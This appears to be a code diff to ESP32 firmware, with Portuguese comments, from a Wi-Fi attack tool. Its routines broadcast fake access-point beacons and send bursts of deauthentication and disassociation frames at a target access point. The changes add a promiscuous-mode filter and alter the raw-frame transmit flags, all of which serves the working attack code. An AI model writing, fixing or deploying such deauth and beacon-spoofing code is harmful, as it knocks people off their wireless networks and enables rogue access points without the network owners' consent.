@@ -142,7 +142,8 @@ static inline uint16_t nextSeq() {
 
 // ── Callback promíscuo vazio (necessário para tx funcionar) ──
 static void IRAM_ATTR emptySnifferCB(void* buf, wifi_promiscuous_pkt_type_t type) {
-  (void)buf; (void)type;
+  // Just to make sure we don't trigger anything weird
+  return;
 }
 
 // ── Controle de canal ─────────────────────────────────────
@@ -172,6 +173,12 @@ static void attackInit() {
 
   // CRÍTICO: registrar callback ANTES de ligar modo promíscuo
   esp_wifi_set_promiscuous_rx_cb(&emptySnifferCB);
+
+  // Filtrar apenas o necessário para evitar erros de frame não suportado no log
+  wifi_promiscuous_filter_t filter;
+  filter.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+  esp_wifi_set_promiscuous_filter(&filter);
+
   esp_wifi_set_promiscuous(true);
 
   _curChannel    = 0xFF;  // força set no primeiro uso
@@ -266,7 +273,7 @@ static void sendBeacon(const FakeAP& ap) {
   int frameLen = tailStart + BEACON_TAIL_LEN;
 
   attackSetChannel(ap.channel);
-  esp_wifi_80211_tx(WIFI_IF_STA, beaconBuf, frameLen, false);
+  esp_wifi_80211_tx(WIFI_IF_STA, beaconBuf, frameLen, true);
 }
 
 // Envia deauth + disassoc em rajada para um AP alvo
@@ -288,8 +295,8 @@ static void sendDeauth(const uint8_t* apMac, uint8_t channel, uint8_t reason) {
     disassocBuf[22] = deauthBuf[22];
     disassocBuf[23] = deauthBuf[23];
 
-    esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf,   sizeof(deauthBuf),   false);
-    esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, sizeof(disassocBuf), false);
+    esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf,   sizeof(deauthBuf),   true);
+    esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, sizeof(disassocBuf), true);
   }
 }
 
